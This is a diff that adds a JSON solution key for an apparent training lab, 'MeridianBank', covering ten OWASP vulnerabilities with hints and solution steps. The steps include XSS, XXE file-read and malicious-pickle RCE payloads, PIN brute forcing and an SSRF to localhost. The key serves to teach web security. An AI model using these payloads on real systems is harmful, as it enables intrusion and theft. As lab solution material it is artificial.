@@ -1,0 +1,111 @@
+{
+  "lab": "MeridianBank",
+  "intro": "Online banking. Customers log in with an account number + 4-digit PIN. 10 flags. Start as customer 10000001 / PIN 4821.",
+  "order": "A05 → A03 → A02 → A07 → A09/A10 (admin) · A01, A04, A06, A08 need only a customer login.",
+  "vulns": [
+    {
+      "code": "A01", "name": "Broken Access Control (forced browsing)",
+      "where": "/lab2/admin/accounts",
+      "hint": "The admin console links a report the developer forgot to protect — the page only checks that you're logged in, not that you're an admin. Browse straight to it.",
+      "steps": [
+        "Log in as a normal customer (<code>10000001</code> / <code>4821</code>).",
+        "<code>/robots.txt</code> hints that <code>/admin/</code> paths exist. Go directly to the admin report:",
+        "<code>/lab2/admin/accounts</code> — you are not an admin, but the page loads anyway (missing function-level access control).",
+        "The flag is shown on the all-accounts report."
+      ]
+    },
+    {
+      "code": "A02", "name": "Cryptographic Failures",
+      "where": "/lab2/backup.sql + /lab2/.env",
+      "hint": "The SSN field is 'encrypted' with XOR using a HARDCODED key — and that key is leaked in the exposed .env. Recover the key, then reverse the cipher.",
+      "steps": [
+        "Get the hardcoded key from the exposed config: <code>/lab2/.env</code> → <code>SSN_KEY=meridian-ssn-key-2024</code>.",
+        "Get the vault account's <code>ssn_enc</code> from <code>/lab2/backup.sql</code> (account <code>10000000</code>).",
+        "It is base64(XOR(data, key)). Base64-decode, then XOR each byte with the repeating key:",
+        "<code>python3 -c \"import base64;k=b'meridian-ssn-key-2024';c=base64.b64decode('&lt;ssn_enc&gt;');print(bytes(b^k[i%len(k)] for i,b in enumerate(c)).decode())\"</code> — the output is the flag."
+      ]
+    },
+    {
+      "code": "A03", "name": "Injection (Reflected XSS)",
+      "where": "/lab2/search?q=",
+      "hint": "The payee search echoes your search term back into the page WITHOUT escaping it — so any HTML or JavaScript you type runs in the browser.",
+      "steps": [
+        "Search for some HTML first, e.g. <code>&lt;b&gt;hi&lt;/b&gt;</code> — notice it renders as <b>bold</b> instead of plain text. That means the input isn't escaped.",
+        "Now inject a script payload: <code>&lt;script&gt;alert(1)&lt;/script&gt;</code> (or <code>&lt;img src=x onerror=alert(1)&gt;</code>).",
+        "The script runs in your browser — that's a Reflected XSS, and the flag appears when you submit a working payload.",
+        "Impact: a crafted link could run JavaScript in a victim's logged-in session (steal their cookie, act as them)."
+      ]
+    },
+    {
+      "code": "A04", "name": "Insecure Design (negative transfer)",
+      "where": "/lab2/transfer",
+      "hint": "The transfer amount isn't checked to be positive. The sender is debited by the amount — so what happens with a NEGATIVE amount?",
+      "steps": [
+        "Log in, open <b>Transfer</b> (<code>/lab2/transfer</code>).",
+        "Send a transfer with amount <code>-500</code> to any account (e.g. 10000002).",
+        "Your own balance goes UP and the flag appears."
+      ]
+    },
+    {
+      "code": "A05", "name": "Security Misconfiguration",
+      "where": "/lab2/debug/config",
+      "hint": "A debugging endpoint was left enabled in production. /robots.txt hints where (/debug/). It dumps the live app config to anyone.",
+      "steps": [
+        "Check <code>/lab2/robots.txt</code> — it disallows <code>/debug/</code>, so something lives there.",
+        "Fetch <code>/lab2/debug/config</code> — it dumps the running configuration with no authentication.",
+        "The flag is in the config dump (next to the real SECRET_KEY). The exposed <code>/lab2/.env</code> is another misconfig — it leaks the SSN key used in A02."
+      ]
+    },
+    {
+      "code": "A06", "name": "Vulnerable & Outdated Components (XXE)",
+      "where": "/lab2/import",
+      "hint": "The 'import statement' feature parses XML with an outdated library that resolves external entities. Think XXE — read a file with a SYSTEM entity.",
+      "steps": [
+        "Log in and open <b>Import</b> (<code>/lab2/import</code>).",
+        "Submit an XML document that defines an external entity pointing at a server file:",
+        "<code>&lt;?xml version=\"1.0\"?&gt;&lt;!DOCTYPE r [&lt;!ENTITY xxe SYSTEM \"file:///app/secret_a06.txt\"&gt;]&gt;&lt;r&gt;&amp;xxe;&lt;/r&gt;</code>",
+        "The parsed output shows the file's contents — the flag. (<code>file:///etc/passwd</code> also works to prove real file disclosure.)"
+      ]
+    },
+    {
+      "code": "A07", "name": "Identification & Authentication Failures (PIN brute force)",
+      "where": "/lab2/login",
+      "hint": "A 4-digit PIN, no lockout, no rate limit. That's only 10,000 possibilities — script it. The vault account is 10000000.",
+      "steps": [
+        "Brute-force the PIN for account <code>10000000</code> at <code>/lab2/login</code> (loop 0000–9999; a 302 redirect = success).",
+        "The seeded PIN is <code>4242</code>.",
+        "The admin dashboard then shows the flag (and unlocks the admin tools for A09/A10)."
+      ]
+    },
+    {
+      "code": "A08", "name": "Software & Data Integrity Failures (pickle cookie RCE)",
+      "where": "/lab2/welcome",
+      "hint": "Click 'Remember this device' and look at the new cookie — it's a base64 Python pickle, and the server deserializes whatever you send back.",
+      "steps": [
+        "Log in, click <b>Remember this device</b>, then visit <code>/lab2/welcome</code> — note the <code>device</code> cookie is base64-encoded pickle.",
+        "Build a malicious pickle locally:",
+        "<code>import pickle, base64, builtins<br>class E:<br>&nbsp;&nbsp;def __reduce__(self): return (builtins.eval, (\"open('/app/secret_a08.txt').read()\",))<br>print(base64.b64encode(pickle.dumps(E())).decode())</code>",
+        "Set the <code>device</code> cookie to that value and request <code>/lab2/welcome</code> — the deserialized result (the file contents = flag) is shown. (Full RCE works too, e.g. <code>subprocess.check_output(['id'])</code>.)"
+      ]
+    },
+    {
+      "code": "A09", "name": "Security Logging & Monitoring Failures",
+      "where": "/lab2/admin/audit", "depends": "A07",
+      "hint": "As admin, read the fraud-monitoring feed. After your brute force and negative transfer, what was recorded?",
+      "steps": [
+        "With the admin session from A07, open <code>/lab2/admin/audit</code>.",
+        "None of your attacks were captured — the note about disabled fraud monitoring contains the flag."
+      ]
+    },
+    {
+      "code": "A10", "name": "Server-Side Request Forgery (SSRF)",
+      "where": "/lab2/admin/webhook", "depends": "A07",
+      "hint": "The admin 'webhook tester' fetches any URL from the bank's servers. Point it somewhere internal.",
+      "steps": [
+        "With admin access (A07), open <b>Webhook tester</b> (<code>/lab2/admin/webhook</code>).",
+        "Enter the internal-only endpoint: <code>http://127.0.0.1:8002/internal/admin</code>.",
+        "The fetched response contains the flag."
+      ]
+    }
+  ]
+}
